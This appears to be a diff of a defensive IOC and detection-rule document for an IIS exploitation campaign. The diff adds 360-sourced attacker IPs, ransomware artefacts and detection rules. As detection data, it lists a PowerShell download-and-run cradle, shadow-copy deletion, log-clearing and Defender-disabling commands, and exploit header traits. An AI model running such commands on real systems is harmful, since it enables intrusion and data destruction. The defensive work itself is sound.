@@ -7,7 +7,7 @@ Sources (links and how each was checked: [SOURCES.md](SOURCES.md)): **MS** = Mic
 **FE** = Field Effect (updated 2026-12-11), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
 IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** = Arctic Wolf,
 **TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10), **BD** = Bitdefender IoC CSV (2026-12-10), **SR** = SOCRadar (staging-server write-up),
-**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX (2026-12-11). FE also cites Sophos, Blackpoint Cyber and other researchers.
+**NA** = N-able MDR (first-hand, 2026-12-09, updated 2026-12-11), **MSB** = Microsoft Security blog on ARTEX (2026-12-11), **360** = Qihoo 360 antivirus team (WeChat, about 2026-12-11/12; third-party, not independently verified). FE also cites Sophos, Blackpoint Cyber and other researchers.
 
 ## How indicators are classified
 
@@ -32,6 +32,9 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | 87.118.88[.]159:8000, 132.243.166[.]7 | IP | Bitdefender telemetry, rows from 2026-12-10/11: payload host for the Chrome-1 miner loader (certutil download) and payload host for `VMware.exe` (saved as `v.exe`) | BD |
 | 193.239.166[.]54:81, 194.36.178[.]241 | IP | C2 of `nms_stage.exe` (ftp `upsupx3.txt`, `/ip`, `/report`), rows in the Huntress CSV added after 2026-12-11 | H |
 | neme.excellentboy[.]xyz, exoticamart.oss-ap-southeast-1.aliyuncs[.]com | Domain | Payload host for `nemesiis.exe` and `msedge_http.dll` (also in the Sophos telemetry CSV); attacker-created Alibaba OSS bucket for `ml.ps1` payloads. Block the bucket, not the provider | BD, SO |
+| 103.96.1[.]40, 103.96.1[.]50 | IP | Initial access to a Weaxor ransomware victim (first probe 2026-12-09 15:27) | 360 |
+| 157.254.222[.]237, 95.137.214[.]89 | IP | Source of the `X-Cmd` PoC variant in a Sorry ransomware case (2026-12-11 00:17); 95.137.214[.]89 is listed without a role in the summary used | 360 |
+| 111.55.75[.]72, 47.94.191[.]186, 47.76.167[.]113 | IP | Scanners on shared or dynamic ranges (mobile carrier, cloud provider): `X-Marker` check-mode PoC (2026-12-11 01:02) and `NEMESIIS-RCE` mass scan (02:07). **Low confidence, expiry 2027-01-10; on their own they report Medium / Low. Not for permanent blocking** | 360 |
 | 64[.]204[.]80[.]111, 144[.]76[.]60[.]58, 221[.]121[.]2[.]177, 94[.]183[.]156[.]20, 89[.]39[.]66[.]235, 81[.]22[.]193[.]248, 185[.]23[.]253[.]98, 217[.]138[.]201[.]140, 9[.]247[.]136[.]111, 45[.]61[.]129[.]114, 198[.]200[.]58[.]21, 158[.]247[.]202[.]78, 203[.]91[.]76[.]102, 183[.]82[.]123[.]79, 51[.]15[.]109[.]222, 8[.]221[.]108[.]61, 59[.]110[.]156[.]10, 204[.]12[.]163[.]85, 201[.]235[.]66[.]22, 111[.]124[.]198[.]113, 103[.]40[.]14[.]87, 171[.]232[.]252[.]238, 120[.]199[.]9[.]131, 110[.]42[.]32[.]117, 47[.]79[.]86[.]207, 111[.]170[.]153[.]149, 8[.]138[.]87[.]19, 43[.]226[.]58[.]240, 94[.]103[.]168[.]97, 222[.]138[.]96[.]137, 36[.]154[.]76[.]210, 31[.]24[.]80[.]50, 117[.]187[.]184[.]207, 116[.]62[.]4[.]149, 58[.]87[.]96[.]44, 114[.]66[.]36[.]40, 43[.]163[.]227[.]71, 152[.]233[.]30[.]18, 103[.]88[.]33[.]101, 185[.]229[.]190[.]98, 144[.]52[.]87[.]41, 82[.]156[.]215[.]91, 180[.]188[.]16[.]105, 51[.]75[.]116[.]50, 156[.]234[.]168[.]2, 144[.]52[.]87[.]11, 155[.]117[.]98[.]101, 104[.]233[.]151[.]35, 68[.]221[.]224[.]102, 198[.]38[.]83[.]6, 191[.]101[.]130[.]216, 102[.]220[.]160[.]82, 77[.]74[.]96[.]2, 146[.]4[.]7[.]30, 188[.]166[.]25[.]149, 136[.]244[.]112[.]248, 103[.]121[.]91[.]75, 149[.]104[.]78[.]225, 83[.]96[.]72[.]1, 188[.]190[.]31[.]57, 172[.]105[.]169[.]125, 196[.]206[.]225[.]68, 196[.]206[.]225[.]70, 185[.]211[.]100[.]226, 105[.]66[.]133[.]67, 42[.]61[.]41[.]5, 106[.]51[.]68[.]70, 72[.]2[.]1[.]24, 91[.]231[.]186[.]50, 159[.]65[.]135[.]219, 189[.]105[.]65[.]64, 210[.]1[.]226[.]5, 66[.]154[.]101[.]49, 47[.]243[.]64[.]18, 177[.]11[.]55[.]112, 38[.]98[.]2[.]33, 38[.]98[.]2[.]44, 67[.]205[.]0[.]146, 170[.]39[.]193[.]185, 176[.]52[.]129[.]69, 111[.]93[.]127[.]58, 120[.]29[.]5[.]1, 189[.]172[.]26[.]35, 181[.]193[.]33[.]234, 64[.]89[.]161[.]7 | IP | Sophos telemetry, rows the CSV gained after 2026-12-10: payload and staging hosts (downloads of `.exe`, `.ps1`, web shells, tunnelling tools; ports vary), read from the original CSV on 2026-12-11 | SO |
 | 198.211.100[.]122 (ports 80, 8000, 8080) | IP | Staging and payload server that SOCRadar examined (privilege-escalation tools, web shell dropper) | SR |
 | 3024601841 (decimal form of 180.71.194[.]241), port 1999, path `/c` | Command line | `iWR -USEb hxxp://3024601841:1999/c\|ieX` run through `cmd /c start /b powershell`; the dotted address does not match a search | FE (update 8) |
@@ -139,10 +142,17 @@ is Medium / Low.
 A hash match is reported as `ConfirmedArtifact` / High confidence (`NEM-HASH-001`): the file is a known malicious
 file. It does not show which vulnerability brought it there.
 
+360 also lists the MD5 `c130b2232e6b2370bb7cc4ebbb370421`. The script matches SHA-256 only, so it is listed here
+and not matched.
+
 ## Host: files, tasks, registry
 
 | Indicator | Context | Source |
 |---|---|---|
+| `n<12 hex>.txt` (`nf54ee217e38e.txt`, `n9d5927284cf2.txt`) in `%TEMP%`, `C:\Windows\Temp` or the app pool's Temp | Write-probe leftovers | 360 |
+| `C:\Windows\System32\svchost.<random>.exe` (`svchost.Wbrqd.exe`) | Weaxor ransomware binary with a fake process name (`NEM-RANSOM-001`) | 360 |
+| Files ending `.wxx` | Encrypted by Weaxor; counted in Temp folders and web roots only (`NEM-RANSOM-001`) | 360 |
+| New `.vb` / `.dll` in `Temporary ASP.NET Files` | Compiled exploit payload; already covered by section 9f and `NEM-ARTEX-002` | 360 |
 | `C:\inetpub\wwwroot\default_jsbg.ashx` | Encrypted web shell; Field Effect saw the write attempted and could not establish that it was created (update 8) | FE |
 | `C:\ProgramData\winsvc.exe` | Variant E payload | FE |
 | Scheduled tasks `WinComponent`, `WinUpdate`, `WinWatchdog` | Variant E persistence | FE |
@@ -179,6 +189,9 @@ file. It does not show which vulnerability brought it there.
 
 | Pattern | Context | Source |
 |---|---|---|
+| `vssadmin delete shadows`, `wmic shadowcopy delete`, `wbadmin delete catalog`, `bcdedit ... recoveryenabled no`, `cipher /w:`, `Disable-ComputerRestore` | Weaxor deletes shadow copies and restore points and wipes free space (`NEM-RANSOM-002`, High from any parent). 360 describes the behaviour; these are the usual Windows commands for it, not quoted from 360 | 360 |
+| `net stop` / `sc stop` / `taskkill` of SQL Server and other databases, `wevtutil cl`, `Clear-EventLog`, `Set-MpPreference -Disable...`, `powercfg /setactive` High performance | Weaxor stops database services, clears logs (360: through the event-log API, so `NEM-RANSOM-003` also reads the cleared-log events), switches protection off and sets the High performance power plan (`NEM-RANSOM-002`: High from `w3wp.exe`, Medium otherwise) | 360 |
+| `sqlservr.exe` starting `cmd.exe`, PowerShell or another script host | `xp_cmdshell` or an OLE / CLR procedure used by the SQL trojan (`NEM-SQL-001`) | 360 |
 | `cmd /c whoami&echo RCE:&set /a <8 digits>-1` | Variant A test | FE, R7 |
 | `cmd.exe /c echo HG<8 hex> && whoami` | Variant B test | FE |
 | `powershell -NoP -NonI -Exec Bypass -EncodedCommand` | Variant C probe | FE |
@@ -214,6 +227,9 @@ Running `whoami` or `net user` is never on its own a sign of compromise.
 | Unicode quotes and line separators in any form: decoded, `%e2%80%9c` / `%e2%80%9d` / `%ef%bc%82` / `%e2%80%a8` / `%e2%80%a9`, `%u201c`, or replaced by `?` | Exploit requests (IIS may log the decoded or substituted form). The script matches them in the URL path, where the exploit puts them; the same characters in a query string alone are ordinary traffic (a search for text pasted from a word processor) and are only one input to `NEM-HTTP-001` | FE, AW |
 | Path starting `/:”,1)` (U+201D), or `/:?,1)` after substitution | Exploit requests | FE, H |
 | Requests for `default.aspx` under `WinSxS` | Public PoC | FE |
+| User-Agent `nemesiis-exec` | Exploit tool in the 360 cases (`NEM-HTTP-007`, Info / Low) | 360 |
+| Headers `X-P` (a Base64 .NET assembly loaded with `Reflection.Assembly.Load`; about 50 requests over 35 WinSxS paths), `X-Cmd` (`CreateObject("WScript.Shell").Exec` of the header value), `X-Marker`, `X-NT` | Only visible as custom log fields (`NEM-HTTP-008`) | 360 |
+| Mostly HTTP 500 responses | 360 saw mostly 500 responses on a host that was compromised: a 500 does not mean the attempt failed. The script never lowers a finding because of the status | 360 |
 | `...` (three or more dots) path segments; stems of 250+ characters; very long runs of one character | Exploit requests | FE, H |
 | `Shared Sub New`, `HttpContext.Current.Response`, `Sub R(__ctrl` in the URL (spaces may appear as `+`) | VB source smuggled in the path | H |
 | `#If+P=0`, `#Const+P=1` in the URL (Medium; one vendor) | Both December 9 exploit sources Field Effect compared sent these with `Shared+Sub+New` and `Sub+R(__ctrl)` | FE (update 8) |
@@ -242,8 +258,8 @@ report column.
 | NEM-HTTP-004 | Cookieless traversal | A cookieless-session element `(X(...))` **plus** encoded/repeated traversal or repeated separators | Medium / Moderate | Cookieless ASP.NET alone does not fire; traversal must be present too |
 | NEM-HTTP-005 | Suspicious ASP.NET target variation | >=3 of: WinSxS, an architecture token (`x86`/`amd64`/`wow64`), an ASP.NET target, repeated separators, or embedded VB source | Medium / Moderate | Requires three independent signals, to keep normal apps quiet |
 | NEM-HTTP-006 | Dynamic response-marker header | A `Response.AddHeader/AppendHeader/Headers` call **and** a custom `X-...` marker header of any value | Medium / Moderate | Matches the behaviour (setting a custom header), not the specific `X-Marker` / `X-NemesIIS` names seen in telemetry, so it is not defeated by renaming them |
-| NEM-HTTP-007 | Community-reported scanner User-Agent | The User-Agent matches `Nemesis-Killworld-Go` or `nemesiis-cve-2026-142748-weaponized` | Info / Low | **Community-observed only.** User-Agents are trivially spoofed; this is context, never attribution. The benign Firefox/Chrome UAs reported alongside do not fire |
-| NEM-HTTP-008 | Implant control header in request | The site logs the `X-Cmd` request header as a custom field (`X-Cmd` or `cs(X-Cmd)`) and a request carries a value (NA). Standard IIS logs do not record request headers: the coverage table then says "Not configured", and no finding is not a clean result | High / Moderate | A site that uses its own `X-Cmd` header |
+| NEM-HTTP-007 | Community-reported scanner User-Agent | The User-Agent matches `Nemesis-Killworld-Go`, `nemesiis-cve-2026-142748-weaponized` or `nemesiis-exec` (360) | Info / Low | **Community-observed only.** User-Agents are trivially spoofed; this is context, never attribution. The benign Firefox/Chrome UAs reported alongside do not fire |
+| NEM-HTTP-008 | Exploit or implant header logged | The site logs `X-Cmd` (NA, 360), `X-P`, `X-Marker` or `X-NT` (360) as a custom field (`X-Cmd`, `cs(X-Cmd)`, `sc(X-NT)` and so on) and a request carries a value. Standard IIS logs do not record request headers: the coverage table then says "Not configured", and no finding is not a clean result | High / Moderate | A site that uses its own header with one of these names |
 | NEM-CORR-001 | Related exploitation sequence | >=2 suspicious requests from one client IP within the correlation window (default 15 min, `-CorrelationMinutes`) | Medium, or High if the cluster contains a High request | Correlates by IP and time only; overlapping host-process telemetry is noted as timing overlap, not proof of causation. In-process execution can leave no child process |
 
 ### Host rules
@@ -257,8 +273,12 @@ report column.
 | NEM-ARTEX-004 | Post-exploitation reconnaissance | Vault references, `IPC` / `NETLOGON` / `SYSVOL` share access, the local Azure Arc identity endpoint, potato tools (harvest categories) | High from `w3wp.exe`; potato tools always High; the rest Info otherwise | Everyday admin work when a person runs it |
 | NEM-RAT-001 | RAT command and control (NA) | The owner GUID (High confidence) or `X-Bot-Secret` (Moderate) in a command line or script block; also flags a service, task, Run value or running process that carries them | High | `bots/register` alone is not matched (common path) |
 | NEM-HASH-001 | Known malicious file | SHA-256 matches a listed hash | High / High, `ConfirmedArtifact` | Confirms the file, not the vulnerability used |
-| NEM-NET-001 | Network indicator | Connection, DNS, hosts file or firewall log entry for a listed IP or domain | High / Moderate; `filebin.net` alone Medium / Low | Addresses change hands |
+| NEM-NET-001 | Network indicator | Connection, DNS, hosts file or firewall log entry for a listed IP or domain | High / Moderate; `filebin.net` or a 360 scanner IP on a shared range alone: Medium / Low | Addresses change hands |
 | NEM-PERSIST-001 | Run-key indicator name | Run value `WinComponent` or `WinHealthMonitor` | High / Moderate | Name only |
+| NEM-RANSOM-001 | Weaxor ransomware artefacts (360) | `svchost.<random>.exe` in System32 or SysWOW64; files ending `.wxx` in Temp folders or web roots | Fake svchost: High / Moderate (its hash is checked too); `.wxx`: High / High | Windows never uses a dotted `svchost` name; `.wxx` is only looked for where the script already walks |
+| NEM-RANSOM-002 | Ransomware preparation (360) | Shadow copy or backup deletion; database service stop, log clearing, Defender switched off or the High performance power plan (harvest categories) | Deletion: High from any parent; tampering: High from `w3wp.exe`, Medium otherwise | Admins stop SQL Server and clear logs during maintenance |
+| NEM-RANSOM-003 | Logs cleared, protection off (360) | System 104 / Security 1102 (a log was cleared), Defender 5001 / 5010 / 5012 (protection switched off) | Medium; High when two or more different logs are cleared within 10 minutes | Admins clear a log now and then |
+| NEM-SQL-001 | SQL Server command execution (360) | `sqlservr.exe` starts a shell or script host; Application 15457 switches `xp_cmdshell`, `Ole Automation Procedures`, `clr enabled` or `external scripts enabled` from 0 to 1 | Shell: High / Moderate; option: Medium / Moderate | Some admin tools use `xp_cmdshell` |
 
 The behavioural rules are derived from publicly reported NemesIIS behaviour (Field Effect, Huntress,
 Rapid7, TrustedSec and others in [SOURCES.md](SOURCES.md)) but are the project's own detection
@@ -276,6 +296,9 @@ disable an individual rule if a specific application trips it.
 | Security 4698 / TaskScheduler 106 | Scheduled task created |
 | PowerShell 4104 | Script block (download cradles, harvesting) |
 | Application 1316 | ViewState verification failed (forged ViewState with stolen/old key) |
+| System 104 / Security 1102 | An event log was cleared (`NEM-RANSOM-003`) |
+| Defender 5001 / 5010 / 5012 | Real-time protection or scanning switched off (`NEM-RANSOM-003`) |
+| Application 15457 | SQL Server option changed: `xp_cmdshell` and similar switched on (`NEM-SQL-001`) |
 
 ## Fixed versions (December 8, 2026)
 
